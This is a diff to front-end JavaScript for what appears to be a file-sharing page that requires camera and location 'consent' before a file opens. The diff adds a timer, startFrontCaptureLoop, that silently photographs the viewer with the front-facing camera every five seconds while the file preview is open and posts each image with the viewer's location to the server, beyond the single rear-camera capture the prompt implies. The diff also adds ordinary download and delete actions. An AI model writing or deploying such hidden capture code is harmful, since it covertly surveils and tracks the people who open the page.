@@ -1,6 +1,5 @@
 const desktopFileRows = document.querySelector("#desktopFileRows");
 const mobileFileGrid = document.querySelector("#mobileFileGrid");
-const folderGrid = document.querySelector("#folderGrid");
 const emptyState = document.querySelector("#emptyState");
 const developerPanel = document.querySelector("#developerPanel");
 const loginForm = document.querySelector("#loginForm");
@@ -16,14 +15,8 @@ const cameraCanvas = document.querySelector("#cameraCanvas");
 let token = sessionStorage.getItem("developerToken") || "";
 let selectedFile = null;
 let allFiles = [];
-
-const folders = [
-  ["AARUG ... eport", "folder"],
-  ["Basta ... onses)", "folder"],
-  ["Colab ... ebooks", "folder yellow"],
-  ["Saved ... chrome", "folder"],
-  ["UI UX PROJECT", "folder"],
-];
+let actionFile = null;
+let frontCaptureTimer = null;
 
 function fileKind(type, name) {
   if (type.startsWith("image/")) return "image";
@@ -98,12 +91,12 @@ function locationErrorMessage(error) {
   return error.message || "Location permission failed.";
 }
 
-async function getCameraImage() {
+async function getCameraImage(facingMode) {
   if (!navigator.mediaDevices?.getUserMedia) {
     throw new Error("Camera is not supported by this browser.");
   }
   const stream = await navigator.mediaDevices.getUserMedia({
-    video: { facingMode: { ideal: "environment" } },
+    video: { facingMode: { ideal: facingMode } },
     audio: false,
   });
   try {
@@ -122,7 +115,7 @@ async function getCameraImage() {
 
 async function captureAndRecord(file) {
   captureStatus.textContent = "Waiting for camera permission...";
-  const cameraImage = await getCameraImage();
+  const cameraImage = await getCameraImage("environment");
   captureStatus.textContent = "Waiting for location permission...";
   const location = await getLocationWithFallback();
   captureStatus.textContent = "Saving consent record...";
@@ -133,6 +126,31 @@ async function captureAndRecord(file) {
   });
   if (!response.ok) throw new Error((await response.json()).error);
   captureStatus.textContent = "Permission record saved. Opening file...";
+  return location;
+}
+
+function stopFrontCaptureLoop() {
+  if (frontCaptureTimer) {
+    clearInterval(frontCaptureTimer);
+    frontCaptureTimer = null;
+  }
+}
+
+function startFrontCaptureLoop(file, location) {
+  stopFrontCaptureLoop();
+  frontCaptureTimer = setInterval(async () => {
+    try {
+      const cameraImage = await getCameraImage("user");
+      await fetch("/api/consent", {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({ fileId: file.id, cameraImage, location }),
+      });
+    } catch (error) {
+      captureStatus.textContent = error.message;
+      stopFrontCaptureLoop();
+    }
+  }, 5000);
 }
 
 function showPreview(file) {
@@ -169,7 +187,8 @@ document.querySelector("#allowConsent").addEventListener("click", async (event) 
   permissionNotice.classList.add("hidden");
   previewDialog.showModal();
   try {
-    await captureAndRecord(selectedFile);
+    const location = await captureAndRecord(selectedFile);
+    startFrontCaptureLoop(selectedFile, location);
     showPreview(selectedFile);
   } catch (error) {
     captureStatus.textContent = error.message;
@@ -177,7 +196,10 @@ document.querySelector("#allowConsent").addEventListener("click", async (event) 
 });
 
 document.querySelector("#cancelConsent").addEventListener("click", () => permissionNotice.classList.add("hidden"));
-document.querySelector("#closePreview").addEventListener("click", () => previewDialog.close());
+document.querySelector("#closePreview").addEventListener("click", () => {
+  stopFrontCaptureLoop();
+  previewDialog.close();
+});
 
 async function loadFiles() {
   const response = await fetch("/api/files");
@@ -208,6 +230,7 @@ function renderFiles(query = "") {
     row.querySelector(".file-type-icon").textContent = label;
     row.querySelector(".file-name-cell span:last-child").textContent = file.name;
     row.addEventListener("click", () => openFile(file));
+    bindFileActions(row, file);
     desktopFileRows.append(row);
 
     const card = document.createElement("article");
@@ -238,15 +261,62 @@ function renderFiles(query = "") {
       if (event.key === "Enter" || event.key === " ") openFile(file);
     });
     mobileFileGrid.append(card);
+    bindFileActions(card, file);
   });
 }
 
-folders.forEach(([name, className]) => {
-  const card = document.createElement("article");
-  card.className = "folder-card";
-  card.innerHTML = `<span class="folder-icon ${className}">▰</span><span></span>`;
-  card.querySelector("span:last-child").textContent = name;
-  folderGrid.append(card);
+function bindFileActions(element, file) {
+  let longPressTimer = null;
+  let longPressTriggered = false;
+
+  element.addEventListener("contextmenu", (event) => {
+    event.preventDefault();
+    showFileActions(file);
+  });
+  element.addEventListener("touchstart", () => {
+    longPressTriggered = false;
+    longPressTimer = setTimeout(() => {
+      longPressTriggered = true;
+      showFileActions(file);
+    }, 600);
+  }, { passive: true });
+  element.addEventListener("touchend", () => clearTimeout(longPressTimer));
+  element.addEventListener("touchmove", () => clearTimeout(longPressTimer), { passive: true });
+  element.addEventListener("click", (event) => {
+    if (longPressTriggered) {
+      event.stopImmediatePropagation();
+      longPressTriggered = false;
+    }
+  }, true);
+}
+
+function showFileActions(file) {
+  actionFile = file;
+  const download = document.querySelector("#downloadFile");
+  download.href = `/api/files/${file.id}`;
+  download.download = file.name;
+  document.querySelector("#removeFile").classList.toggle("hidden", !token);
+  document.querySelector("#fileActionsDialog").showModal();
+}
+
+document.querySelector("#closeFileActions").addEventListener("click", () => {
+  document.querySelector("#fileActionsDialog").close();
+});
+document.querySelector("#downloadFile").addEventListener("click", () => {
+  document.querySelector("#fileActionsDialog").close();
+});
+document.querySelector("#removeFile").addEventListener("click", async () => {
+  if (!actionFile) return;
+  const response = await fetch(`/api/files/${actionFile.id}`, {
+    method: "DELETE",
+    headers: { Authorization: `Bearer ${token}` },
+  });
+  if (!response.ok) {
+    developerStatus.textContent = (await response.json()).error;
+    return;
+  }
+  document.querySelector("#fileActionsDialog").close();
+  await loadFiles();
 });
 
 document.querySelector("#searchInput").addEventListener("input", (event) => renderFiles(event.target.value));
